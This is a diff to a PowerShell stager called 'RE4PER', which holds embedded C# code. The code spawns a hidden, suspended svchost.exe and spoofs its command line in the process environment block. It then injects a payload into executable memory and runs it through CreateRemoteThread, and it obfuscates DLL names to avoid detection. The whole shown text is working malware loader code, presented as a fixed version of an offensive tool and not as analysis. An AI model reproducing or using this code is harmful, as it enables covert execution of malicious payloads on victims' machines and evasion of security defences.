@@ -1,5 +1,5 @@
 # ============================================================
-# RE4PER — Absolute Zero-Disk .tmp Stager
+# RE4PER — Absolute Zero-Disk .tmp Stager (FIXED)
 # No .exe on disk, no flags, memory only.
 # ============================================================
 
@@ -28,53 +28,81 @@ $s = @'
 using System;
 using System.Runtime.InteropServices;
 using System.Text;
+
 public class M {
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l", SetLastError = true, CharSet = CharSet.Unicode)]
-    public static extern bool C(string a, string b, IntPtr c, IntPtr d, bool e, uint f, IntPtr g, string h, ref S i, out P j);
+    public static extern bool CreateProcess(string a, string b, IntPtr c, IntPtr d, bool e, uint f, IntPtr g, string h, ref STARTUPINFO i, out PROCESS_INFORMATION j);
+    
     [DllImport("n"+"t"+"d"+"l"+"l"+"."+"d"+"l"+"l")]
-    public static extern int N(IntPtr a, int b, ref B c, int d, out int e);
+    public static extern int NtQueryInformationProcess(IntPtr a, int b, ref PBI c, int d, out int e);
+    
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool R(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
+    public static extern bool ReadProcessMemory(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
+    
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool W(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
+    public static extern bool WriteProcessMemory(IntPtr a, IntPtr b, byte[] c, int d, out IntPtr e);
+    
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern IntPtr V(IntPtr a, IntPtr b, uint c, uint d, uint e);
+    public static extern IntPtr VirtualAllocEx(IntPtr a, IntPtr b, uint c, uint d, uint e);
+    
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern IntPtr T(IntPtr a, IntPtr b, uint c, IntPtr d, IntPtr e, uint f, IntPtr g);
+    public static extern IntPtr CreateRemoteThread(IntPtr a, IntPtr b, uint c, IntPtr d, IntPtr e, uint f, IntPtr g);
+    
     [DllImport("k"+"e"+"r"+"n"+"e"+"l"+"3"+"2"+"."+"d"+"l"+"l")]
-    public static extern bool S(IntPtr a);
+    public static extern bool ResumeThread(IntPtr a);
     
     [StructLayout(LayoutKind.Sequential)]
-    public struct B { public IntPtr r1; public IntPtr p; public IntPtr r2; public IntPtr r3; public IntPtr u; public IntPtr r4; }
+    public struct PBI { public IntPtr r1; public IntPtr p; public IntPtr r2; public IntPtr r3; public IntPtr u; public IntPtr r4; }
+    
     [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
-    public struct S { public uint a; public string b; public string c; public string d; public uint e, f, g, h, i, j, k, l; public short m, n; public IntPtr o, p, q, r; }
+    public struct STARTUPINFO { public uint cb; public string lpReserved; public string lpDesktop; public string lpTitle; public uint dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags; public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError; }
+    
     [StructLayout(LayoutKind.Sequential)]
-    public struct P { public IntPtr a, b; public uint c, d; }
+    public struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public uint dwProcessId, dwThreadId; }
 
-    public static void X(byte[] y, string z) {
-        S si = new S(); si.a = (uint)Marshal.SizeOf(si); si.l = 1; si.m = 0;
-        P pi = new P();
-        C(null, "C:\\Windows\\System32\\svchost.exe", IntPtr.Zero, IntPtr.Zero, false, 0x08000004, IntPtr.Zero, "C:\\Windows\\System32", ref si, out pi);
+    public static void X(byte[] payload, string spoofName) {
+        STARTUPINFO si = new STARTUPINFO(); 
+        si.cb = (uint)Marshal.SizeOf(si); 
+        si.dwFlags = 0x00000001; // STARTF_USESHOWWINDOW
+        si.wShowWindow = 0;      // SW_HIDE
         
-        B pbi = new B(); int rl = 0; N(pi.a, 0, ref pbi, Marshal.SizeOf(pbi), out rl);
+        PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
+        
+        // CREATE_SUSPENDED (4) | CREATE_NO_WINDOW (0x08000000)
+        CreateProcess(null, "C:\\Windows\\System32\\svchost.exe", IntPtr.Zero, IntPtr.Zero, false, 0x08000004, IntPtr.Zero, "C:\\Windows\\System32", ref si, out pi);
+        
+        // PEB Spoof
+        PBI pbi = new PBI(); 
+        int rl = 0; 
+        NtQueryInformationProcess(pi.hProcess, 0, ref pbi, Marshal.SizeOf(pbi), out rl);
+        
         bool x64 = IntPtr.Size == 8;
-        byte[] ptr = new byte[x64 ? 8 : 4]; IntPtr rb;
-        R(pi.a, (IntPtr)((long)pbi.p + (x64 ? 0x20 : 0x10)), ptr, ptr.Length, out rb);
+        byte[] ptr = new byte[x64 ? 8 : 4]; 
+        IntPtr rb;
+        
+        ReadProcessMemory(pi.hProcess, (IntPtr)((long)pbi.p + (x64 ? 0x20 : 0x10)), ptr, ptr.Length, out rb);
         long pp = x64 ? BitConverter.ToInt64(ptr, 0) : BitConverter.ToInt32(ptr, 0);
-        byte[] us = new byte[16]; R(pi.a, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), us, 16, out rb);
+        
+        byte[] us = new byte[16]; 
+        ReadProcessMemory(pi.hProcess, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), us, 16, out rb);
+        
         IntPtr bf = (IntPtr)(x64 ? BitConverter.ToInt64(us, 8) : BitConverter.ToInt32(us, 4));
         ushort ml = BitConverter.ToUInt16(us, 2);
-        byte[] nb = Encoding.Unicode.GetBytes(z);
+        byte[] nb = Encoding.Unicode.GetBytes(spoofName);
+        
         if (nb.Length <= ml) {
-            W(pi.a, bf, new byte[ml], ml, out rb);
-            W(pi.a, bf, nb, nb.Length, out rb);
-            W(pi.a, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), BitConverter.GetBytes((ushort)nb.Length), 2, out rb);
+            WriteProcessMemory(pi.hProcess, bf, new byte[ml], ml, out rb);
+            WriteProcessMemory(pi.hProcess, bf, nb, nb.Length, out rb);
+            WriteProcessMemory(pi.hProcess, (IntPtr)(pp + (x64 ? 0x60 : 0x38)), BitConverter.GetBytes((ushort)nb.Length), 2, out rb);
         }
 
-        IntPtr mem = V(pi.a, IntPtr.Zero, (uint)y.Length, 0x3000, 0x40);
-        W(pi.a, mem, y, y.Length, out rb);
-        T(pi.a, IntPtr.Zero, 0, mem, IntPtr.Zero, 0, IntPtr.Zero);
-        S(pi.b);
+        // Alloc & Inject
+        IntPtr mem = VirtualAllocEx(pi.hProcess, IntPtr.Zero, (uint)payload.Length, 0x3000, 0x40);
+        WriteProcessMemory(pi.hProcess, mem, payload, payload.Length, out rb);
+        
+        // Execute
+        CreateRemoteThread(pi.hProcess, IntPtr.Zero, 0, mem, IntPtr.Zero, 0, IntPtr.Zero);
+        ResumeThread(pi.hThread);
     }
 }
 '@
